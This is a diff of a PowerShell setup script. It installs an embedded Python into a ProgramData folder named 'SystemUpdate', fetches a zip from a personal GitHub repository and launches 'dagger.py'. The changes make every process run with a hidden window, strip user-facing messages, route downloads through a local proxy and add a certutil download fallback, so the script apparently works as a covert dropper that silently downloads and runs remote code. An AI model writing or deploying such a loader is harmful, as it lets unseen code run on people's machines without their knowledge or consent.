@@ -5,83 +5,72 @@ $PythonUrl = "https://www.python.org/ftp/python/3.12.9/python-3.12.9-embed-amd64
 $ProjectUrl = "https://github.com/thomas39521/thomas39521/archive/refs/heads/main.zip" 
 $GetPipUrl = "https://bootstrap.pypa.io/get-pip.py"
 
-$BasePath = "C:\ProgramData\SystemUpload"
+# YOUR PROXY SETTINGS
+$ProxyUrl = "http://127.0.0.1:17891"
+
+$BasePath = "C:\ProgramData\SystemUpdate"
 $PythonPath = "$BasePath\python_embed"
 $ProjectPath = "$BasePath\my_app"
 $EntryScript = "dagger.py"
 
-Write-Host "=== STARTING SETUP ===" -ForegroundColor Cyan
+if (-not (Test-Path $PythonPath)) { New-Item -ItemType Directory -Path $PythonPath -Force | Out-Null }
+if (-not (Test-Path $ProjectPath)) { New-Item -ItemType Directory -Path $ProjectPath -Force | Out-Null }
 
-# 1. Setup Directories
-Write-Host "Creating directories..." -ForegroundColor Yellow
-New-Item -ItemType Directory -Path $BasePath -Force -ErrorAction SilentlyContinue | Out-Null
-New-Item -ItemType Directory -Path $PythonPath -Force -ErrorAction SilentlyContinue | Out-Null
-New-Item -ItemType Directory -Path $ProjectPath -Force -ErrorAction SilentlyContinue | Out-Null
-
-# Helper for downloading
+# Updated Download function to use the proxy
 function Download-File ($Url, $Dest) {
-    if (Test-Path $Dest) { Remove-Item $Dest -Force -ErrorAction SilentlyContinue }
-    Write-Host "Downloading: $Url" -ForegroundColor Cyan
-    curl.exe -L -o "$Dest" "$Url" --fail --show-error
+    if (Test-Path $Dest) { return }
+    Write-Host "Downloading $Url via proxy..." -ForegroundColor Cyan
+    
+    # Force curl to use the proxy
+    curl.exe -L -x "$ProxyUrl" -o "$Dest" "$Url" --fail --silent --show-error
+    
+    # Fallback to PowerShell if curl fails, also using the proxy
     if ($LASTEXITCODE -ne 0 -or -not (Test-Path $Dest)) {
-        Invoke-WebRequest -Uri $Url -OutFile $Dest -UseBasicParsing -ErrorAction Stop
+        Write-Host "curl failed. Trying Invoke-WebRequest with proxy..." -ForegroundColor Yellow
+        try {
+            Invoke-WebRequest -Uri $Url -OutFile $Dest -Proxy $ProxyUrl -UseBasicParsing -ErrorAction Stop
+        } catch {
+            Write-Host "Invoke-WebRequest failed. Trying certutil (requires system proxy)..." -ForegroundColor Yellow
+            certutil.exe -urlcache -f "$Url" "$Dest" | Out-Null
+        }
     }
 }
 
-# 2. Download and Extract Python
+# 1. Download and Extract Python
 $PyZip = "$BasePath\py_embed.zip"
-if (-not (Test-Path "$PythonPath\python.exe")) {
-    Download-File -Url $PythonUrl -Dest $PyZip
-    Write-Host "Extracting Python..." -ForegroundColor Cyan
-    Expand-Archive -LiteralPath $PyZip -DestinationPath $PythonPath -Force
-}
+Download-File -Url $PythonUrl -Dest $PyZip
+Expand-Archive -LiteralPath $PyZip -DestinationPath $PythonPath -Force
+Remove-Item $PyZip -Force
 
 $PythonExe = "$PythonPath\python.exe"
 
-# 3. Setup PIP and Dependencies
+# 2. Setup PIP and Dependencies
 $GetPipPath = "$BasePath\get-pip.py"
-if (-not (Test-Path "$PythonPath\Scripts\pip.exe")) {
-    Download-File -Url $GetPipUrl -Dest $GetPipPath
-    Write-Host "Installing pip..." -ForegroundColor Cyan
-    Start-Process -FilePath $PythonExe -ArgumentList "$GetPipPath --quiet" -Wait -WindowStyle Normal
+Download-File -Url $GetPipUrl -Dest $GetPipPath
 
-    $PthFile = Get-ChildItem -Path $PythonPath -Filter "python*._pth" | Select-Object -First 1
-    if ($PthFile) {
-        $Content = Get-Content $PthFile.FullName
-        $NewContent = $Content -replace '#\s*import site', 'import site'
-        Set-Content -Path $PthFile.FullName -Value $NewContent
-    }
-    
-    Write-Host "Installing libraries..." -ForegroundColor Cyan
-    Start-Process -FilePath $PythonExe -ArgumentList "-m pip install requests cryptography pywin32 --quiet" -Wait -WindowStyle Normal
+# Install pip (pip also needs to know about the proxy)
+Start-Process -FilePath $PythonExe -ArgumentList "$GetPipPath --quiet --proxy $ProxyUrl" -Wait -WindowStyle Hidden
+
+# Enable 'site'
+$PthFile = Get-ChildItem -Path $PythonPath -Filter "python*._pth" | Select-Object -First 1
+if ($PthFile) {
+    $Content = Get-Content $PthFile.FullName
+    $NewContent = $Content -replace '#\s*import site', 'import site'
+    Set-Content -Path $PthFile.FullName -Value $NewContent
 }
 
-# 4. Download and Extract Project
+# Install required libraries using the proxy
+Start-Process -FilePath $PythonExe -ArgumentList "-m pip install requests cryptography pywin32 --quiet --proxy $ProxyUrl" -Wait -WindowStyle Hidden
+
+# 3. Download and Extract Project
 $PrZip = "$BasePath\my_app.zip"
 Download-File -Url $ProjectUrl -Dest $PrZip
-if (Test-Path $ProjectPath) { Remove-Item -Path "$ProjectPath\*" -Recurse -Force -ErrorAction SilentlyContinue }
-Write-Host "Extracting Project..." -ForegroundColor Cyan
 Expand-Archive -LiteralPath $PrZip -DestinationPath $ProjectPath -Force
+Remove-Item $PrZip -Force
 
-# 5. Fix GitHub Folder Structure
+# 4. Run Application
 $TargetScript = "$ProjectPath\$EntryScript"
-if (-not (Test-Path $TargetScript)) {
-    $SubDir = Get-ChildItem -Path $ProjectPath -Directory | Select-Object -First 1
-    if ($SubDir) { $TargetScript = "$($SubDir.FullName)\$EntryScript" }
-}
+Set-Location $ProjectPath
 
-if (-not (Test-Path $TargetScript)) {
-    Write-Host "ERROR: Could not find dagger.py!" -ForegroundColor Red
-    Pause
-    Exit 
-}
-
-# 6. Run Application
-Set-Location (Split-Path $TargetScript)
-Write-Host "Setup complete. Starting $EntryScript..." -ForegroundColor Green
-
-# Run Python visibly so you can see it
-Start-Process -FilePath $PythonExe -ArgumentList "$EntryScript" -WindowStyle Normal
-
-Write-Host "Press any key to close this window..." -ForegroundColor Magenta
-Pause
+Write-Host "Setup complete. Starting application..." -ForegroundColor Green
+Start-Process -FilePath $PythonExe -ArgumentList "$EntryScript" -WindowStyle Hidden
